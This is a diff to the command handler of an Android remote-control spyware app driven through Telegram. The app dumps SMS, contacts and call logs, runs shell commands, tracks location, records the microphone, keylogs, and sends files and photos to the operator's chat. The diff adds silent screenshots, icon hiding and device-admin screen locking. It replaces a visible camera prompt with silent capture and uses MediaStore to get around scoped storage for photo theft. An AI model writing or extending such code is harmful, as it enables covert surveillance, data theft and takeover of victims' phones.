@@ -14,12 +14,12 @@ import android.os.Environment;
 import android.os.Vibrator;
 import android.provider.CallLog;
 import android.provider.ContactsContract;
+import android.provider.MediaStore;
 import android.telephony.SmsManager;
 import android.telephony.TelephonyManager;
 import android.widget.Toast;
 import org.json.JSONObject;
 import java.io.*;
-import java.net.HttpURLConnection;
 import java.net.URL;
 import java.net.URLConnection;
 import java.text.SimpleDateFormat;
@@ -56,12 +56,13 @@ public class CommandHandler {
             case "/info": Telegram.sendText(chat, info()); break;
             case "/battery": Telegram.sendText(chat, battery()); break;
             case "/wifi": Telegram.sendText(chat, wifi()); break;
-            case "/apps": Telegram.sendText(chat, apps()); break;
+            case "/apps": Telegram.sendText(chat, apps(false)); break;
+            case "/sys_apps": Telegram.sendText(chat, apps(true)); break;
             case "/ls": Telegram.sendText(chat, listDir(arg)); break;
             case "/cd": cd(arg); Telegram.sendText(chat, "cwd: " + cwd.getAbsolutePath()); break;
             case "/pwd": Telegram.sendText(chat, cwd.getAbsolutePath()); break;
-            case "/dl": downloadFile(chat, arg); break;
-            case "/up": uploadFromUrl(chat, arg); break;
+            case "/up": uploadLocal(chat, arg); break;
+            case "/download": downloadUrl(chat, arg); break;
             case "/zip": zipAndSend(chat, arg); break;
             case "/shell": Telegram.sendText(chat, shell(arg)); break;
             case "/sms": Telegram.sendText(chat, dumpSms(arg)); break;
@@ -71,8 +72,7 @@ public class CommandHandler {
             case "/loc": Telegram.sendText(chat, location()); break;
             case "/track": track(chat, arg); break;
             case "/track_stop": LocationTracker.get(ctx).stop(chat); break;
-            case "/cam": legacyCam(chat, arg); break;
-            case "/silent_cam": silentCam(chat, arg); break;
+            case "/cam": silentCam(chat, arg); break;
             case "/mic": mic(chat, arg); break;
             case "/audio_loop": AudioLoop.get(ctx).start(chat, parseInt(arg, 10)); break;
             case "/audio_stop": AudioLoop.get(ctx).stop(chat); break;
@@ -82,10 +82,17 @@ public class CommandHandler {
             case "/notifs_clear": deleteFile(chat, "notifs.txt"); break;
             case "/clip": Telegram.sendText(chat, clipboard()); break;
             case "/photos": photos(chat, parseInt(arg, 3)); break;
+            case "/screenshot": screenshot(chat); break;
             case "/open": openUrl(arg); Telegram.sendText(chat, "opened"); break;
             case "/toast": toast(arg); Telegram.sendText(chat, "ok"); break;
+            case "/tts": tts(arg); Telegram.sendText(chat, "speaking"); break;
             case "/vibrate": vibrate(arg); Telegram.sendText(chat, "vibrating"); break;
+            case "/volume": volume(chat, arg); break;
+            case "/flash": flash(chat, arg); break;
             case "/call": call(arg); Telegram.sendText(chat, "calling " + arg); break;
+            case "/lock": lockScreen(chat); break;
+            case "/hide": hideApp(true); Telegram.sendText(chat, "app hidden"); break;
+            case "/show": hideApp(false); Telegram.sendText(chat, "app visible"); break;
             case "/admin": admin(chat); break;
             case "/selfdestruct": selfDestruct(chat); break;
             case "/wipe": wipe(chat, arg); break;
@@ -103,22 +110,22 @@ public class CommandHandler {
             "/battery — battery status\n" +
             "/wifi — wifi info + scan\n" +
             "/apps — installed packages\n" +
+            "/sys_apps — system packages\n" +
             "/ls [path] — list files\n" +
             "/cd <path> — change dir\n" +
             "/pwd — current dir\n" +
-            "/dl <path> — download file\n" +
-            "/up <url> — upload from url\n" +
+            "/up <path> — upload file to TG\n" +
+            "/download <url> — download from url\n" +
             "/zip <path> — zip folder, send\n" +
-            "/shell <cmd> — run shell\n" +
-            "/sms [n] — dump SMS\n" +
+            "/shell <cmd> — run shell (e.g. /shell id)\n" +
+            "/sms [n] — dump SMS history\n" +
             "/sms_send <num> <text> — send SMS\n" +
             "/contacts — contacts\n" +
             "/calls [n] — call log\n" +
             "/loc — current location\n" +
             "/track <min> — live location\n" +
             "/track_stop — stop tracking\n" +
-            "/cam — camera (UI)\n" +
-            "/silent_cam <front|back> — silent camera\n" +
+            "/cam [front|back] — silent camera\n" +
             "/mic <sec> — record mic\n" +
             "/audio_loop <sec> — loop audio chunks\n" +
             "/audio_stop — stop loop\n" +
@@ -126,12 +133,19 @@ public class CommandHandler {
             "/keylog_clear — clear keylog\n" +
             "/notifs — dump notifications\n" +
             "/notifs_clear — clear notifs\n" +
-            "/clip — read clipboard\n" +
-            "/photos [n] — recent photos (days)\n" +
+            "/clip — read clipboard (fg only)\n" +
+            "/photos [n] — photos from last n days\n" +
+            "/screenshot — take screenshot\n" +
             "/open <url> — open URL\n" +
             "/toast <text> — show toast\n" +
+            "/tts <text> — speak text\n" +
             "/vibrate [ms] — vibrate\n" +
+            "/volume <0-100> — set volume\n" +
+            "/flash <on|off> — toggle flashlight\n" +
             "/call <num> — call\n" +
+            "/lock — lock screen\n" +
+            "/hide — hide app icon\n" +
+            "/show — show app icon\n" +
             "/admin — activate device admin\n" +
             "/selfdestruct — uninstall self\n" +
             "/wipe <path> — delete directory";
@@ -201,12 +215,14 @@ public class CommandHandler {
         } catch (Exception e) { return "err: " + e.getMessage(); }
     }
 
-    private String apps() {
+    private String apps(boolean sysOnly) {
         try {
-            List<android.content.pm.PackageInfo> pkgs = ctx.getPackageManager()
-                .getInstalledPackages(0);
+            List<android.content.pm.PackageInfo> pkgs = ctx.getPackageManager().getInstalledPackages(0);
             StringBuilder sb = new StringBuilder();
             for (android.content.pm.PackageInfo p : pkgs) {
+                boolean isSys = (p.applicationInfo.flags & android.content.pm.ApplicationInfo.FLAG_SYSTEM) != 0;
+                if (sysOnly && !isSys) continue;
+                if (!sysOnly && isSys) continue;
                 sb.append(p.packageName).append("\n");
                 if (sb.length() > 3800) break;
             }
@@ -237,7 +253,7 @@ public class CommandHandler {
         if (f.isDirectory()) cwd = f;
     }
 
-    private void downloadFile(long chat, String arg) throws Exception {
+    private void uploadLocal(long chat, String arg) throws Exception {
         File f = new File(arg);
         if (!f.isAbsolute()) f = new File(cwd, arg);
         if (!f.exists()) { Telegram.sendText(chat, "not found"); return; }
@@ -245,7 +261,7 @@ public class CommandHandler {
         Telegram.sendDocument(chat, f, f.getAbsolutePath() + " (" + f.length() + "b)");
     }
 
-    private void uploadFromUrl(long chat, String urlStr) throws Exception {
+    private void downloadUrl(long chat, String urlStr) throws Exception {
         URL u = new URL(urlStr);
         String name = new File(u.getPath()).getName();
         if (name.isEmpty()) name = "file_" + System.currentTimeMillis();
@@ -268,8 +284,7 @@ public class CommandHandler {
             File src = arg.isEmpty() ? cwd : new File(arg);
             if (!src.isAbsolute()) src = new File(cwd, arg);
             if (!src.exists()) { Telegram.sendText(chat, "not found"); return; }
-            File out = new File(Environment.getExternalStorageDirectory(),
-                "z_" + System.currentTimeMillis() + ".zip");
+            File out = new File(ctx.getCacheDir(), "z_" + System.currentTimeMillis() + ".zip");
             ZipOutputStream zos = new ZipOutputStream(new FileOutputStream(out));
             zipRec(src, src.getName() + "/", zos);
             zos.close();
@@ -298,7 +313,7 @@ public class CommandHandler {
     }
 
     private String shell(String cmd) {
-        if (cmd.isEmpty()) return "usage: /shell <cmd>";
+        if (cmd.isEmpty()) return "usage: /shell <cmd> (e.g. /shell id, /shell ls -l /sdcard)";
         try {
             Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c", cmd});
             BufferedReader r = new BufferedReader(new InputStreamReader(p.getInputStream()));
@@ -409,25 +424,6 @@ public class CommandHandler {
         LocationTracker.get(ctx).start(chat, min);
     }
 
-    private void legacyCam(long chat, String arg) throws Exception {
-        File out = new File(Environment.getExternalStorageDirectory(),
-            "cam_" + System.currentTimeMillis() + ".jpg");
-        Intent i = new Intent(android.provider.MediaStore.ACTION_IMAGE_CAPTURE);
-        i.putExtra(android.provider.MediaStore.EXTRA_OUTPUT, Uri.fromFile(out));
-        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
-        ctx.startActivity(i);
-    long deadline = System.currentTimeMillis() + 15000;
-        while (System.currentTimeMillis() < deadline) {
-            if (out.exists() && out.length() > 0) break;
-            Thread.sleep(500);
-        }
-        if (out.exists() && out.length() > 0) {
-            Telegram.sendPhoto(chat, out, "photo " + out.length() + "b");
-        } else {
-            Telegram.sendText(chat, "cam failed");
-        }
-    }
-
     private void silentCam(long chat, String arg) {
         boolean front = arg.toLowerCase().startsWith("f");
         Telegram.sendText(chat, "capturing " + (front ? "front" : "back") + "...");
@@ -447,8 +443,8 @@ public class CommandHandler {
         int secs = parseInt(arg, 10);
         if (secs > 60) secs = 60;
         if (secs < 1) secs = 1;
-        File out = new File(Environment.getExternalStorageDirectory(),
-            "mic_" + System.currentTimeMillis() + ".m4a");
+        // FIX: use getExternalFilesDir instead of root storage
+        File out = new File(ctx.getExternalFilesDir(null), "mic_" + System.currentTimeMillis() + ".m4a");
         android.media.MediaRecorder r = new android.media.MediaRecorder();
         try {
             r.setAudioSource(android.media.MediaRecorder.AudioSource.MIC);
@@ -496,29 +492,47 @@ public class CommandHandler {
             ClipData d = cm.getPrimaryClip();
             if (d == null || d.getItemCount() == 0) return "(empty)";
             return d.getItemAt(0).coerceToText(ctx).toString();
-        } catch (Exception e) { return "err: " + e.getMessage(); }
+        } catch (Exception e) { return "err (requires foreground): " + e.getMessage(); }
     }
 
     private void photos(long chat, int days) {
         try {
             if (days < 1) days = 1;
-            if (days > 30) days = 30;
             long cutoff = System.currentTimeMillis() - days * 86400_000L;
-            File dcim = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DCIM);
-            File cam = new File(dcim, "Camera");
-            File src = cam.exists() ? cam : dcim;
-            File[] files = src.listFiles();
-            if (files == null) { Telegram.sendText(chat, "no photos"); return; }
+            // FIX: Use MediaStore to bypass Scoped Storage
+            Cursor cursor = ctx.getContentResolver().query(
+                MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
+                new String[]{MediaStore.Images.Media.DATA},
+                MediaStore.Images.Media.DATE_ADDED + " > ?",
+                new String[]{String.valueOf(cutoff / 1000)},
+                MediaStore.Images.Media.DATE_ADDED + " DESC"
+            );
+            if (cursor == null) { Telegram.sendText(chat, "no cursor"); return; }
             int sent = 0;
-            for (File f : files) {
-                if (f.lastModified() < cutoff) continue;
-                if (!f.getName().toLowerCase().matches(".*\\.(jpg|jpeg|png)$")) continue;
-                if (f.length() > 10L * 1024 * 1024) continue;
-                try { Telegram.sendPhoto(chat, f, f.getName()); sent++; } catch (Exception ignored) {}
-                if (sent >= 20) break;
-                Thread.sleep(500);
+            while (cursor.moveToNext() && sent < 20) {
+                String path = cursor.getString(cursor.getColumnIndexOrThrow(MediaStore.Images.Media.DATA));
+                File f = new File(path);
+                if (f.exists() && f.length() < 10L * 1024 * 1024) {
+                    try { Telegram.sendPhoto(chat, f, f.getName()); sent++; } catch (Exception ignored) {}
+                    Thread.sleep(500);
+                }
             }
+            cursor.close();
             Telegram.sendText(chat, "sent " + sent + " photos");
+        } catch (Exception e) { Telegram.sendText(chat, "err: " + e.getMessage()); }
+    }
+
+    private void screenshot(long chat) {
+        try {
+            File out = new File(ctx.getExternalFilesDir(null), "ss_" + System.currentTimeMillis() + ".png");
+            Process p = Runtime.getRuntime().exec("screencap -p " + out.getAbsolutePath());
+            p.waitFor();
+            if (out.exists() && out.length() > 0) {
+                Telegram.sendPhoto(chat, out, "screenshot");
+                out.delete();
+            } else {
+                Telegram.sendText(chat, "screenshot failed (needs permission or root)");
+            }
         } catch (Exception e) { Telegram.sendText(chat, "err: " + e.getMessage()); }
     }
 
@@ -537,12 +551,41 @@ public class CommandHandler {
         } catch (Exception ignored) {}
     }
 
+    private void tts(String text) {
+        try {
+            android.speech.tts.TextToSpeech tts = new android.speech.tts.TextToSpeech(ctx, status -> {});
+            tts.speak(text, android.speech.tts.TextToSpeech.QUEUE_FLUSH, null, "id");
+        } catch (Exception ignored) {}
+    }
+
     private void vibrate(String arg) {
         try {
             int ms = parseInt(arg, 500);
             Vibrator v = (Vibrator) ctx.getSystemService(Context.VIBRATOR_SERVICE);
             if (v != null) v.vibrate(ms);
         } catch (Exception ignored) {}
+    }
+
+    private void volume(long chat, String arg) {
+        try {
+            int vol = Integer.parseInt(arg.trim());
+            android.media.AudioManager am = (android.media.AudioManager) ctx.getSystemService(Context.AUDIO_SERVICE);
+            if (am != null) {
+                int max = am.getStreamMaxVolume(android.media.AudioManager.STREAM_MUSIC);
+                int index = (int) ((vol / 100.0) * max);
+                am.setStreamVolume(android.media.AudioManager.STREAM_MUSIC, index, 0);
+                Telegram.sendText(chat, "volume set to " + vol + "%");
+            }
+        } catch (Exception e) { Telegram.sendText(chat, "usage: /volume <0-100>"); }
+    }
+
+    private void flash(long chat, String arg) {
+        try {
+            android.hardware.camera2.CameraManager cm = (android.hardware.camera2.CameraManager) ctx.getSystemService(Context.CAMERA_SERVICE);
+            String id = cm.getCameraIdList()[0];
+            cm.setTorchMode(id, arg.trim().equalsIgnoreCase("on"));
+            Telegram.sendText(chat, "flash " + arg.trim());
+        } catch (Exception e) { Telegram.sendText(chat, "err: " + e.getMessage()); }
     }
 
     private void call(String num) {
@@ -557,6 +600,29 @@ public class CommandHandler {
                 ctx.startActivity(i);
             } catch (Exception ignored) {}
         }
+    }
+
+    private void lockScreen(long chat) {
+        try {
+            android.app.admin.DevicePolicyManager dpm = (android.app.admin.DevicePolicyManager) ctx.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            android.content.ComponentName cn = new android.content.ComponentName(ctx, AdminReceiver.class);
+            if (dpm != null && dpm.isAdminActive(cn)) {
+                dpm.lockNow();
+                Telegram.sendText(chat, "locked");
+            } else {
+                Telegram.sendText(chat, "admin not active");
+            }
+        } catch (Exception e) { Telegram.sendText(chat, "err: " + e.getMessage()); }
+    }
+
+    private void hideApp(boolean hide) {
+        try {
+            android.content.pm.PackageManager pm = ctx.getPackageManager();
+            android.content.ComponentName cn = new android.content.ComponentName(ctx, MainActivity.class);
+            int state = hide ? android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+                             : android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_ENABLED;
+            pm.setComponentEnabledSetting(cn, state, android.content.pm.PackageManager.DONT_KILL_APP);
+        } catch (Exception ignored) {}
     }
 
     private void admin(long chat) {
@@ -579,9 +645,14 @@ public class CommandHandler {
 
     private void selfDestruct(long chat) {
         try {
-            Telegram.sendText(chat, "uninstalling...");
-            Intent i = new Intent(Intent.ACTION_DELETE);
-            i.setData(Uri.parse("package:" + ctx.getPackageName()));
+            Telegram.sendText(chat, "opening uninstall prompt...");
+            Intent i;
+            if (Build.VERSION.SDK_INT >= 29) {
+                i = new Intent(android.provider.Settings.ACTION_MANAGE_APPLICATIONS_SETTINGS);
+            } else {
+                i = new Intent(Intent.ACTION_DELETE);
+                i.setData(Uri.parse("package:" + ctx.getPackageName()));
+            }
             i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
             ctx.startActivity(i);
         } catch (Exception e) {
@@ -607,4 +678,4 @@ public class CommandHandler {
         if (f.delete()) n++;
         return n;
     }
-                            }
+                    }
